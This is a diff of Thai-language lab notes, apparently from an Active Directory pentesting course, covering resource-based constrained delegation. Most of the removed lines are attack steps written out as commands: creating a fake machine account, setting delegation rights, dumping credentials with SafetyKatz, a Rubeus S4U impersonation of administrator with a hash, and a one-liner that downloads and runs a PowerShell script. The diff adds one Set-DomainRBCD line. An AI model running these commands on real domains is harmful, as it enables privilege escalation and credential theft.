@@ -25,70 +25,11 @@
 Find-InterestingDomainACL | ?{$_.identityreferencename -match 'ciadmin'}
 ```
 
-**ขั้นที่ 1: สร้าง computer account ของตัวเอง (ถ้ายังไม่มี)**
-
 ```powershell
-# ใช้ Powermad
-New-MachineAccount -MachineAccount FAKE01 -Password (ConvertTo-SecureString "P@ssw0rd123!" -AsPlainText -Force)
+Set-DomainRBCD -Identity dcorp-mgmt -DelegateFrom 'dcorp-studentx$' -Verbose
 ```
 
-**ขั้นที่ 2: หา computer object เป้าหมายที่เรามีสิทธิ์เขียน attribute ได้**
 
-```powershell
-Get-DomainComputer -Identity TARGET-PC | Get-ObjectAcl -ResolveGUIDs | Where-Object {$_.ActiveDirectoryRights -match "WriteProperty|GenericWrite"}
-```
-
-**ขั้นที่ 3: เขียน SID ของ FAKE01 ลงใน attribute ของเครื่องเป้าหมาย (ตั้งค่าว่า "ฉันอนุญาตให้ FAKE01 ปลอมตัวแทนใครก็ได้เข้ามาหาฉัน")**
-
-```powershell
-$FAKE01_SID = Get-DomainComputer FAKE01 -Properties objectsid | Select -Expand objectsid
-```
-หรือ ไม่ต้องใช้ Powerview
-```powershell
-$FAKE01SID = ([System.Security.Principal.NTAccount]"dcorp\FAKE01$").Translate([System.Security.Principal.SecurityIdentifier]).Value
-```
-
-```powershell
-$SD = New-Object Security.AccessControl.RawSecurityDescriptor -ArgumentList "O:BAD:(A;;CCDCLCSWRPWPDTLOCRSDRCWDWO;;;$FAKE01_SID)"
-
-$SDBytes = New-Object byte[] ($SD.BinaryLength)
-
-$SD.GetBinaryForm($SDBytes, 0)
-
-Get-DomainComputer TARGET-PC | Set-DomainObject -Set @{'msds-allowedtoactonbehalfofotheridentity'=$SDBytes}
-```
-
-**ขั้นที่ 4: ใช้ Rubeus ทำ S4U (เหมือน Constrained Delegation แต่ใช้ credential ของ FAKE01 แทน)**
-
-```powershell
-C:\AD\Tools\Loader.exe -Path C:\AD\Tools\SafetyKatz.exe -args "sekurlsa::evasive-logonpasswords" "exit" > C:\AD\Tools\keys.txt
-```
-
-```powershell
-C:\AD\Tools\Loader.exe -path C:\AD\Tools\Rubeus.exe -args s4u /user:dcorp-std668$ /rc4:2668a14008a72bc3eca80866ab74fe12148949cfa17067cf46192764adafa416 /msdsspn:http/dcorp-mgmt /impersonateuser:administrator /ptt
-```
-
-```powershell
-C:\AD\Tools\Loader.exe -path C:\AD\Tools\Rubeus.exe -args s4u /user:dcorp-std668$ /rc4:<NTLM_HASH> /msdsspn:http/dcorp-mgmt /impersonateuser:administrator /ptt
-```
-
-# หรือ
-
-```powershell
-iex (New-Object System.NET.WebClient).DownloadString('http://172.16.100.68/PowerView.ps1')
-```
-
-**บรรทัดที่ 2**
-
-```powershell
-Set-DomainRBCD -Identity dcorp-mgmt -DelegateFrom 'dcorp-std668$' -Verbose
-```
-
-**บรรทัดที่ 3**
-
-```powershell
-Get-DomainRBCD
-```
 
 ## ✅ ผลลัพธ์ที่ได้ (What You Get)
 
